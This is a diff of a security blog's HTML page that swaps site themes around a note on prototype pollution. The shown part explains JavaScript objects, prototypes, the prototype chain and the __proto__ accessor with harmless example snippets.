@@ -1,316 +1,146 @@
-<!doctype html>
-<html lang="en">
-<head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>root💀senseicat:~#</title>
-  <meta name="description" content="Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.">
-  <meta name="theme-color" content="#e8f2fb">
-  <script>
-    (function () {
-      try {
-        var pref = localStorage.getItem("sensei-theme-v2");
-        if (pref === "dark") document.documentElement.classList.add("dark");
-      } catch (e) {}
-    })();
-  </script>
-  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f25022' d='M2 5.5l9-1.3v7.3H2z'/%3E%3Cpath fill='%237fba00' d='M12.5 4l9.5-1.4v8.9h-9.5z'/%3E%3Cpath fill='%2300a4ef' d='M2 11.9h9v7.4l-9-1.3z'/%3E%3Cpath fill='%23ffb900' d='M12.5 11.9H22v8.9l-9.5-1.5z'/%3E%3C/svg%3E">
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600;700&family=Zen+Kaku+Gothic+New:wght@400;500;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/w7.css?v=2026-12-21b">
-
-<meta name="generator" content="Hexo 8.1.2"></head>
-<body class="window-open win-max">
-
-  <!-- Shared icon sprite -->
-  <svg class="sprite" aria-hidden="true" focusable="false">
-    <defs>
-      <linearGradient id="lg-folder" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#ffedb0"/><stop offset=".45" stop-color="#ffd257"/><stop offset="1" stop-color="#f0a21c"/>
-      </linearGradient>
-      <linearGradient id="lg-doc" x1="0" y1="0" x2="1" y2="1">
-        <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#dceaf7"/>
-      </linearGradient>
-      <linearGradient id="lg-pdf" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#f06a5e"/><stop offset="1" stop-color="#c0271b"/>
-      </linearGradient>
-      <linearGradient id="lg-bin" x1="0" y1="0" x2="1" y2="1">
-        <stop offset="0" stop-color="#eaf8ff" stop-opacity=".95"/><stop offset="1" stop-color="#9cc7e6" stop-opacity=".8"/>
-      </linearGradient>
-      <linearGradient id="lg-star" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#ffe89a"/><stop offset="1" stop-color="#e8a900"/>
-      </linearGradient>
-      <linearGradient id="lg-metal" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#f7fafc"/><stop offset=".38" stop-color="#c3d1dc"/><stop offset=".56" stop-color="#91a5b5"/><stop offset="1" stop-color="#61788a"/>
-      </linearGradient>
-    </defs>
-
-    <symbol id="i-win" viewBox="0 0 24 24">
-      <path fill="#f25022" d="M2 5.6l9-1.35v7.25H2z"/>
-      <path fill="#7fba00" d="M12.6 4.05L22 2.6v8.9h-9.4z"/>
-      <path fill="#00a4ef" d="M2 12.1h9v7.25l-9-1.35z"/>
-      <path fill="#ffb900" d="M12.6 12.1H22v8.9l-9.4-1.45z"/>
-    </symbol>
-
-    <symbol id="i-folder" viewBox="0 0 48 48">
-      <path d="M4 11h14.5l4 5H44a2.5 2.5 0 0 1 2.5 2.5V21H4z" fill="#dfa017"/>
-      <path d="M3 17.5h44.5a2 2 0 0 1 2 2v20a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3z" fill="url(#lg-folder)" stroke="#c98b12" stroke-width=".8"/>
-      <path d="M3 18h46.5v5.5H3z" fill="#fff" opacity=".28"/>
-    </symbol>
-
-    <symbol id="i-doc" viewBox="0 0 48 48">
-      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="url(#lg-doc)" stroke="#8fb4d4"/>
-      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#b9d6ec" stroke="#8fb4d4"/>
-      <g fill="#5b9fd8"><rect x="14" y="20" width="20" height="2.6" rx="1.3"/><rect x="14" y="26" width="20" height="2.6" rx="1.3"/><rect x="14" y="32" width="13" height="2.6" rx="1.3"/></g>
-    </symbol>
-
-    <symbol id="i-pdf" viewBox="0 0 48 48">
-      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="#fff" stroke="#b9c8d5"/>
-      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#dbe7f1" stroke="#b9c8d5"/>
-      <rect x="11" y="22" width="26" height="13" rx="2" fill="url(#lg-pdf)"/>
-      <text x="24" y="32" text-anchor="middle" font-family="Segoe UI, Arial, sans-serif" font-size="9" font-weight="700" fill="#fff">PDF</text>
-    </symbol>
-
-    <symbol id="i-bin" viewBox="0 0 48 48">
-      <path d="M13 17h22l-2 25a3 3 0 0 1-3 2.6H18a3 3 0 0 1-3-2.6z" fill="url(#lg-bin)" stroke="#7caacb"/>
-      <path d="M18 20v19M24 20v19M30 20v19" stroke="#4f88b3" stroke-width="1.6" opacity=".7"/>
-      <path d="M10 12h28v5H10z" fill="#dff0fb" stroke="#7caacb"/>
-      <path d="M19 12l3-5h4l3 5" fill="none" stroke="#7caacb" stroke-width="2"/>
-      <path d="M12 15h24v2H12z" fill="#fff" opacity=".5"/>
-    </symbol>
-
-    <symbol id="i-star" viewBox="0 0 24 24">
-      <path d="M12 2.6l2.9 5.9 6.5.9-4.7 4.6 1.1 6.5-5.8-3.1-5.8 3.1 1.1-6.5L2.6 9.4l6.5-.9z" fill="url(#lg-star)" stroke="#c99700" stroke-width=".7"/>
-    </symbol>
-
-    <symbol id="i-globe" viewBox="0 0 24 24">
-      <circle cx="12" cy="12" r="9" fill="#cfe9ff" stroke="#2f7fc4" stroke-width="1.6"/>
-      <path d="M3.5 9.5h17M3.5 14.5h17M12 3c-2.6 2.4-4 5.6-4 9s1.4 6.6 4 9c2.6-2.4 4-5.6 4-9s-1.4-6.6-4-9z" fill="none" stroke="#2f7fc4" stroke-width="1.4"/>
-    </symbol>
-
-    <symbol id="i-shield" viewBox="0 0 24 24">
-      <path d="M12 2.2l8 3v6.2c0 5-3.3 8.9-8 10.4-4.7-1.5-8-5.4-8-10.4V5.2z" fill="#dcefff" stroke="#2f7fc4" stroke-width="1.5"/>
-      <path d="M8.2 12.2l2.6 2.6 5-5.2" fill="none" stroke="#1c6db3" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
-    </symbol>
-
-    <symbol id="i-term" viewBox="0 0 24 24">
-      <rect x="2" y="4" width="20" height="16" rx="2" fill="#16202b" stroke="#5d7b93"/>
-      <path d="M6 9l3.4 3L6 15" fill="none" stroke="#7fd27f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
-      <path d="M12 15.5h6" stroke="#dfeaf3" stroke-width="1.6" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-github" viewBox="0 0 24 24">
-      <path fill="currentColor" d="M12 .3a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.6-4-1.6-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-5.9 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0C17.3 4.6 18.3 5 18.3 5c.6 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 5.9.4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .3z"/>
-    </symbol>
-
-    <symbol id="i-x" viewBox="0 0 24 24">
-      <path fill="currentColor" d="M18.9 1.2h3.7l-8.1 9.2 9.5 12.6h-7.4l-5.8-7.6-6.6 7.6H.5l8.6-9.8L0 1.2h7.6l5.2 6.9zm-1.3 19.6h2L6.5 3.3H4.3z"/>
-    </symbol>
-
-    <symbol id="i-net" viewBox="0 0 24 24">
-      <rect x="3" y="13" width="3.4" height="7" rx="1" fill="currentColor"/>
-      <rect x="8.7" y="9.5" width="3.4" height="10.5" rx="1" fill="currentColor"/>
-      <rect x="14.4" y="6" width="3.4" height="14" rx="1" fill="currentColor"/>
-      <rect x="20" y="2.5" width="3.4" height="17.5" rx="1" fill="currentColor" opacity=".35"/>
-    </symbol>
-
-    <symbol id="i-vol" viewBox="0 0 24 24">
-      <path d="M3 9.2h3.6L12 4.6v14.8L6.6 14.8H3z" fill="currentColor"/>
-      <path d="M15 8.6a5 5 0 0 1 0 6.8M17.8 6a8.7 8.7 0 0 1 0 12" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-power" viewBox="0 0 24 24">
-      <path d="M12 3v8" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
-      <path d="M6.4 6.2a8 8 0 1 0 11.2 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-info" viewBox="0 0 48 48">
-      <circle cx="24" cy="24" r="20" fill="#dff0ff" stroke="#3c8fd1" stroke-width="2"/>
-      <circle cx="24" cy="15" r="3" fill="#1b5f9e"/>
-      <rect x="21" y="21" width="6" height="16" rx="3" fill="#1b5f9e"/>
-    </symbol>
-
-    <symbol id="i-chev" viewBox="0 0 16 16">
-      <path d="M6 3.5L10.5 8 6 12.5" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
-    </symbol>
-
-
-    <symbol id="i-cat" viewBox="0 0 48 48">
-      <path d="M10.5 19.5L14 6.5l9 6h2l9-6 3.5 13c4.5 5 4.5 13-.5 18-4 4-9.5 6-13 6s-9-2-13-6c-5-5-5-13-.5-18z" fill="#26384a"/>
-      <path d="M17 27h3.2M27.8 27H31" stroke="#bfe7ff" stroke-width="2.4" stroke-linecap="round"/>
-      <path d="M22.4 33h3.2L24 35z" fill="#f0a24a"/>
-      <path d="M13 30l-5.5-1.5M13 34l-5.5 1M35 30l5.5-1.5M35 34l5.5 1" stroke="#8aa3b8" stroke-width="1.3" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-headband" viewBox="0 0 48 48">
-      <path d="M15 31l-7 13 9.5-3.5 3.5 6.5 5.5-13z" fill="#294052" stroke="#1a2c3a"/>
-      <path d="M34 31l7 13-9.5-3.5-3.5 6.5-5.5-13z" fill="#203444" stroke="#1a2c3a"/>
-      <rect x="4" y="16" width="40" height="16" rx="4" fill="url(#lg-metal)" stroke="#4e6475" stroke-width="1.2"/>
-      <rect x="6" y="18" width="36" height="4.5" rx="2" fill="#fff" opacity=".38"/>
-      <path d="M24 36c-6.6 0-11.2-4.4-11.2-10.2S17.4 15.6 24 15.6s11.2 4.4 11.2 10.2S30.6 36 24 36zm0-3.2c4.6 0 8-3.1 8-7S28.6 18.8 24 18.8s-8 3.1-8 7 3.4 7 8 7z" fill="#334a5b" transform="translate(0 1.2)"/>
-      <path d="M24 33.6c-4.9 0-8.8-3.5-8.8-8s3.9-8 8.8-8 8.8 3.5 8.8 8-3.9 8-8.8 8zm0-3c3.5 0 6-2.2 6-5s-2.5-5-6-5-6 2.2-6 5 2.5 5 6 5z" fill="none"/>
-      <circle cx="24" cy="25.6" r="2.4" fill="#334a5b"/>
-    </symbol>
-
-    <symbol id="i-shuriken" viewBox="0 0 24 24">
-      <path d="M12 1.2l2.5 8.3 8.3 2.5-8.3 2.5L12 22.8l-2.5-8.3L1.2 12l8.3-2.5z" fill="currentColor"/>
-      <circle cx="12" cy="12" r="2.1" fill="#0b1a26"/>
-    </symbol>
-
-    <symbol id="i-moon" viewBox="0 0 24 24">
-      <path d="M20.4 14.8A8.8 8.8 0 0 1 9.2 3.6a9 9 0 1 0 11.2 11.2z" fill="currentColor"/>
-    </symbol>
-
-    <symbol id="i-sun" viewBox="0 0 24 24">
-      <circle cx="12" cy="12" r="4.1" fill="currentColor"/>
-      <g stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
-        <path d="M12 2.2v2.3M12 19.5v2.3M2.2 12h2.3M19.5 12h2.3M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
-      </g>
-    </symbol>
-  </svg>
-
-  <div class="wallpaper" aria-hidden="true">
-    <span class="sun"></span>
-    <span class="glow g1"></span>
-    <span class="glow g2"></span>
-    <span class="glow g3"></span>
-    <span class="hill"></span>
-  </div>
-
-  <div class="desktop">
-    <div class="desktop-icons" aria-label="Desktop shortcuts">
-      <a class="dicon" href="/">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg>
-        <span>My Blog</span>
-      </a>
-      <a class="dicon" href="/#notes">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg>
-        <span>Notes</span>
-      </a>
-      <a class="dicon" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-pdf"/></svg>
-        <span>Resume.pdf</span>
-      </a>
-      <button class="dicon" type="button" data-toast="Recycle Bin is empty. Your exploits are safe.">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-bin"/></svg>
-        <span>Recycle Bin</span>
-      </button>
-    </div>
-
-    <div class="workspace">
-      <main class="window" id="win" data-state="open">
-        <header class="titlebar" id="titlebar" title="Double-click to maximize">
-          <span class="tb-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
-          <span class="tb-title">File Explorer</span>
-          <span class="tb-sub">&mdash; Prototype_pollution</span>
-          <div class="window-controls">
-            <button class="wc" type="button" id="btnMin" aria-label="Minimize"><span class="g-min"></span></button>
-            <button class="wc" type="button" id="btnMax" aria-label="Restore down"><span class="g-max"></span></button>
-            <button class="wc wc-close" type="button" id="btnClose" aria-label="Close"><span class="g-close"></span></button>
-          </div>
-        </header>
-
-        <div class="window-frame">
-
-          <div class="explorer">
-            <aside class="sidebar" aria-label="Blog navigation">
-              <h2 class="side-head"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg> Favorites </h2>
-              <a class="side-link" href="/">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Home
-              </a>
-              <a class="side-link" href="/#notes">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Notes
-              </a>
-              <a class="side-link" href="/#articles">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Articles
-              </a>
-              <a class="side-link" href="/#tryhackme">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> TryHackMe
-              </a>
-              <a class="side-link" href="/#hack-the-box">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Hack The Box
-              </a>
-              <a class="side-link" href="/#proving-grounds">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Proving Grounds
-              </a>
-              <a class="side-link" href="/#vulnhub">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> VulnHub
-              </a>
-
-            </aside>
-
-            <section class="content" id="content">
-              
-              <a class="backhome" href="/"><span class="bh-arrow" aria-hidden="true">&larr;</span> Back to Home <span class="bh-jp" lang="ja">ホームへ戻る</span></a>
-              
-              
-              
-              
-              <hr>
-<h4 id="prototype-pollution">Prototype Pollution</h4>
+<!DOCTYPE html><html lang="en-us" theme-mode="dark"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Prototype Pollution | root💀senseicat:~#</title><meta name="keywords" content="Web,Prototype pollution"><meta name="description" content="Prototype Pollution   Prototype pollution is a JavaScript vulnerability that enables an attacker to add arbitrary properties to global object prototypes, which may then be inherited by user-defined o">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Prototype Pollution">
+<meta property="og:url" content="https://senseixenus.github.io/posts/Notes/Web/Prototype_pollution.html">
+<meta property="og:site_name" content="root💀senseicat:~#">
+<meta property="og:description" content="Prototype Pollution   Prototype pollution is a JavaScript vulnerability that enables an attacker to add arbitrary properties to global object prototypes, which may then be inherited by user-defined o">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://github.com/user-attachments/assets/4cfcd0de-8e97-453a-a658-d2e3f5ad89f1">
+<meta property="og:image" content="https://github.com/user-attachments/assets/5b2064f4-e867-4234-812c-ac3c27ba4b48">
+<meta property="og:image" content="https://github.com/user-attachments/assets/debf59e1-cb7b-4ff9-a65d-b6a301e8edb5">
+<meta property="og:image" content="https://github.com/user-attachments/assets/a5430512-7648-473d-af58-f857477efafa">
+<meta property="og:image" content="https://github.com/user-attachments/assets/a759ea1c-ef7d-4552-94c7-248ecad92438">
+<meta property="og:image" content="https://github.com/user-attachments/assets/479ab773-5b4f-4362-83c2-25edd91db428">
+<meta property="article:published_time" content="2025-10-21T20:53:04.000Z">
+<meta property="article:modified_time" content="2025-10-21T20:53:04.000Z">
+<meta property="article:author" content="SENSEIXENUS">
+<meta property="article:tag" content="Prototype pollution">
+<meta property="article:tag" content="Web">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://github.com/user-attachments/assets/4cfcd0de-8e97-453a-a658-d2e3f5ad89f1"><link rel="canonical" href="https://senseixenus.github.io/posts/Notes/Web/Prototype_pollution"><link rel="icon" type="image/x-icon" href="/favicon.ico"><link rel="preload" as="font" crossorigin="anonymous" href="/font/Bender.ttf"><link rel="preload" as="font" crossorigin="anonymous" href="/font/BenderLight.woff2"><link rel="preload" as="font" crossorigin="anonymous" href="/font/JetBrainsMono-Regular.woff2"><link rel="stylesheet" href="/css/arknights.css"><style>@font-face {
+  font-family: Bender;
+  src: local('Bender'), url("/font/Bender.ttf"), url("/font/Bender.otf");
+}
+@font-face {
+  font-family: BenderLight;
+  src: local('BenderLight'), url("/font/BenderLight.woff2") format('woff2');
+}
+@font-face {
+  font-family: 'JetBrains Mono';
+  src: local('JetBrains Mono'), url('/font/JetBrainsMono-Regular.woff2') format('woff2');
+}
+</style><meta name="page-config" content="{&quot;code_fold&quot;:null}"><script class="pjax-js">var config = {"root":"/","code_fold":20,"search":{"preload":false,"activeHolder":"Enter here","blurHolder":"Search","noResult":"Data \"$0\" not found"},"code":{"codeInfo":"$0 - $1 lines","copy":"copy"}};
+var page_config = {
+  code_fold: null
+};
+function updatePageConfig() {
+  var newPageConfig = document.querySelector('meta[name="page-config"]');
+  if (newPageConfig) {
+    page_config = JSON.parse(newPageConfig.content);
+  }
+}
+document.addEventListener('pjax:complete', function() { updatePageConfig(); });
+updatePageConfig();</script><link type="text/css" rel="stylesheet" href="/lib/encrypt/hbe.style.css"><link type="text/css" rel="stylesheet" href="//unpkg.com/lightgallery@2.7.1/css/lightgallery.css"><link type="text/css" rel="stylesheet" href="//unpkg.com/lightgallery@2.7.1/css/lg-zoom.css"><link type="text/css" rel="stylesheet" href="//unpkg.com/lightgallery@2.7.1/css/lg-thumbnail.css"><link type="text/css" rel="stylesheet" href="/lib/fontawesome/css/all.min.css"><script>if (window.localStorage.getItem('theme-mode') === 'light')
+ document.documentElement.setAttribute('theme-mode', 'light')
+if (window.localStorage.getItem('theme-mode') === 'dark')
+ document.documentElement.setAttribute('theme-mode', 'dark')</script><style>@font-face {
+ font-family: BenderLight;
+ src: local('Bender'), url("/font/BenderLight.woff2") format('woff2');
+}
+@font-face {
+ font-family: 'JetBrains Mono';
+ src: local('JetBrains Mono'), url('/font/JetBrainsMono-Regular.woff2') format('woff2');
+}</style><style>:root {
+ --dark-background: url('/img/bk.jpg');
+ --light-background: url('/img/pc-bg.jpg');
+ --theme-encrypt-confirm: 'confirm'
+}</style><script defer src="/js/arknights.js"></script><script defer src="/js/search.js"></script><script async src="//unpkg.com/lightgallery@2.7.1/lightgallery.min.js"></script><script async src="//unpkg.com/lightgallery@2.7.1/plugins/zoom/lg-zoom.min.js"></script><script async src="//unpkg.com/lightgallery@2.7.1/plugins/thumbnail/lg-thumbnail.min.js"></script><script async src="/lib/encrypt/hbe.js"></script><script async src="/js/pjax.js"></script><script class="pjax-js">reset= () => {document.querySelector('.lg-container')?.remove()
+lightGallery(document.getElementById('post-bg'), {
+  plugins: [lgZoom,lgThumbnail],
+  selector: '.item-img'})}</script><script>window.addEventListener("load",() => {pjax = new Pjax({
+ cacheBust: false,
+ selectors: ['title','article','#aside-block','.pjax-js','data-pjax','.vercount','meta[name=page-config]'],
+ switches: {'article': Pjax.switches.sideBySide},
+ switchesOptions: {
+   'article': {
+     classNames: {
+       remove: "pjax-out",
+       add: "pjax-in"
+     }
+   }
+ }
+});
+document.addEventListener("pjax:complete", reset);reset()})</script><script class="pjax-js">reset= () => {document.querySelector('.lg-container')?.remove()
+const postBg = document.querySelector('#post-bg');
+if (postBg) lightGallery(postBg, {
+  plugins: [lgZoom,lgThumbnail],
+  selector: '.item-img'})}</script><script>window.addEventListener("load",() => {pjax = new Pjax({
+ cacheBust: false,
+ selectors: ['title','article','#aside-block','.pjax-js','data-pjax','.vercount','meta[name=page-config]'],
+ switches: {'article': Pjax.switches.sideBySide},
+ switchesOptions: {
+   'article': {
+     classNames: {
+       remove: "pjax-out",
+       add: "pjax-in"
+     }
+   }
+ }
+});
+document.addEventListener("pjax:complete", reset);reset()})</script><meta name="generator" content="Hexo 8.1.2"><link rel="alternate" href="/atom.xml" title="root💀senseicat:~#" type="application/atom+xml">
+</head><body><div class="loading" style="opacity: 0;"><div class="loadingBar left"></div><div class="loadingBar right"></div></div><main><header class="closed"><div class="navBtn"><i class="navBtnIcon"><span class="navBtnIconBar"></span><span class="navBtnIconBar"></span><span class="navBtnIconBar"></span></i></div><nav><div class="navItem" id="search-header"><span class="navItemTitle"><input autocomplete="off" autocorrect="off" autocapitalize="none" placeholder="Search" spellcheck="false" maxlength="50" type="text" id="search-input"></span></div><div class="navItem" id="search-holder"></div><div class="search-popup" tabindex="0"><div id="search-result"></div></div><ol class="navContent"><li class="navItem"><a class="navBlock" href="/"><span class="navItemTitle">Home</span></a></li><li class="navItem" matchdata="categories,tags"><a class="navBlock" href="/archives/"><span class="navItemTitle">Archives</span></a></li><li class="navItem"><a class="navBlock" href="/posts/Notes/Notes.html"><span class="navItemTitle">Notes</span></a></li><li class="navItem"><a class="navBlock" href="/posts/ctf/"><span class="navItemTitle">CTF Writeups</span></a></li><li class="navItem"><a class="navBlock" href="/tags/"><span class="navItemTitle">Tags</span></a></li><li class="navItem"><a class="navBlock" href="/about/"><span class="navItemTitle">About</span></a></li></ol></nav></header><article><div id="post-bg"><div id="post-title"><h1>Prototype Pollution</h1><div id="post-info"><span>First Post: <div class="control"><time datetime="2025-10-21T20:53:04.000Z" id="date"> 2025-10-21</time></div></span></div></div><hr><div id="post-content"><hr>
+<h4 id="prototype-pollution"><a href="#prototype-pollution" class="headerlink" title="prototype-pollution"></a>Prototype Pollution</h4>
 <hr>
 <ul>
 <li>Prototype pollution is a JavaScript vulnerability that enables an attacker to add arbitrary properties to global object prototypes, which may then be inherited by user-defined objects</li>
 <li>Although, prototype pollution is meant to be chained as a gadget with another vulnerability, it lets an attacker control properties of objects that would otherwise be inaccessible. If the application subsequently handles an attacker-controlled property in an unsafe way, this can potentially be chained with other vulnerabilities. In client-side JavaScript, this commonly leads to DOM XSS, while server-side prototype pollution can even result in remote code execution.</li>
 </ul>
 <hr>
-<h3 id="prototype-and-inheritance-in-javascript">Prototype and Inheritance in Javascript</h3>
+<h3 id="prototype-and-inheritance-in-javascript"><a href="#prototype-and-inheritance-in-javascript" class="headerlink" title="prototype-and-inheritance-in-javascript"></a>Prototype and Inheritance in Javascript</h3>
 <hr>
 <ul>
 <li>Javascript uses a prototypal-inheritance model compared to class-model used by other programming languages.</li>
 <li>Objects in js-:It consist of <code>key:value</code> pair known as properties.e.g</li>
 </ul>
-<pre><code class="language-js">const user = {name: &quot;Andrew&quot;,age: 15,role: &quot;admin&quot;};
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> user = &#123;<span class="attr">name</span>: <span class="string">&quot;Andrew&quot;</span>,<span class="attr">age</span>: <span class="number">15</span>,<span class="attr">role</span>: <span class="string">&quot;admin&quot;</span>&#125;;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Access it via bracket notation or dot notation-:</li>
 </ul>
-<pre><code class="language-js">user.name //Andrew
-user['name'] //Andrew
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">user.<span class="property">name</span> <span class="comment">//Andrew</span></span><br><span class="line">user[<span class="string">&#x27;name&#x27;</span>] <span class="comment">//Andrew</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>As well as data, properties may also contain executable functions. In this case, the function is known as a &quot;method&quot;.</li>
 </ul>
-<pre><code class="language-js">const user = {name: &quot;Andrew&quot;,age: 15,role: &quot;admin&quot;,isAdmin: function() {if (this.role === 'admin'){ return true; } else {return false;}}};
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> user = &#123;<span class="attr">name</span>: <span class="string">&quot;Andrew&quot;</span>,<span class="attr">age</span>: <span class="number">15</span>,<span class="attr">role</span>: <span class="string">&quot;admin&quot;</span>,<span class="attr">isAdmin</span>: <span class="keyword">function</span>(<span class="params"></span>) &#123;<span class="keyword">if</span> (<span class="variable language_">this</span>.<span class="property">role</span> === <span class="string">&#x27;admin&#x27;</span>)&#123; <span class="keyword">return</span> <span class="literal">true</span>; &#125; <span class="keyword">else</span> &#123;<span class="keyword">return</span> <span class="literal">false</span>;&#125;&#125;&#125;;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The example above is an &quot;object literal&quot;, which means it was created using curly brace syntax to explicitly declare its properties and their initial values. However, it's important to understand that almost everything in JavaScript is an object under the hood. Throughout these materials, the term &quot;object&quot; refers to all entities, not just object literals.</li>
 </ul>
 <hr>
-<h3 id="prototype-in-javascript">Prototype in Javascript</h3>
+<h3 id="prototype-in-javascript"><a href="#prototype-in-javascript" class="headerlink" title="prototype-in-javascript"></a>Prototype in Javascript</h3>
 <hr>
 <ul>
 <li>Every object in JavaScript is linked to another object of some kind, known as its prototype. By default, JavaScript automatically assigns new objects one of its built-in prototypes. For example, strings are automatically assigned the built-in String.prototype.</li>
 <li>For example-:</li>
 </ul>
-<pre><code class="language-js">let myString = &quot;&quot;;
-Object.getPrototypeOf(myString); //String
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">let</span> myString = <span class="string">&quot;&quot;</span>;</span><br><span class="line"><span class="title class_">Object</span>.<span class="title function_">getPrototypeOf</span>(myString); <span class="comment">//String</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Inheritance way of life in Javascript-: When javascript tries to check a property for an object, it checks if it exists in the object but if it is non-existent, it checks the object's prototype.</li>
 <li>The prototype chain-: Note that an object's prototype is just another object, which should also have its own prototype, and so on. As virtually everything in JavaScript is an object under the hood, this chain ultimately leads back to the top-level Object.prototype, whose prototype is simply null.</li>
-</ul>
-<img width="838" height="472" alt="image" src="https://github.com/user-attachments/assets/4cfcd0de-8e97-453a-a658-d2e3f5ad89f1" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/4cfcd0de-8e97-453a-a658-d2e3f5ad89f1'><img width="838" height="472" alt="image" src="https://github.com/user-attachments/assets/4cfcd0de-8e97-453a-a658-d2e3f5ad89f1" />
 <ul>
 <li>Crucially, objects inherit properties not just from their immediate prototype, but from all objects above them in the prototype chain. In the example above, this means that the username object has access to the properties and methods of both String.prototype and Object.prototype.</li>
 </ul>
 <hr>
-<h3 id="accessing-an-object-s-prototype-using-proto">Accessing an object's prototype using <code>__proto__</code></h3>
+<h3 id="accessing-an-object-s-prototype-using-proto"><a href="#accessing-an-object-s-prototype-using-proto" class="headerlink" title="accessing-an-object-s-prototype-using-proto"></a>Accessing an object's prototype using <code>__proto__</code></h3>
 <hr>
 <ul>
 <li>Every object has a special property that you can use to access its prototype. Although this doesn't have a formally standardized name, <strong>proto</strong> is the de facto standard used by most browsers. If you're familiar with object-oriented languages, this property serves as both a getter and setter for the object's prototype. This means you can use it to read the prototype and its properties, and even reassign them if necessary.As with any property, you can access <strong>proto</strong> using either bracket or dot notation:</li>
 </ul>
-<pre><code class="language-js">let username = &quot;sensei&quot;;
-username.__proto__; //String.prototype
-username.__proto__.__proto__; //Objeect.prototype
-username.__proto__.__proto__.__proto__; //null
-</code></pre>
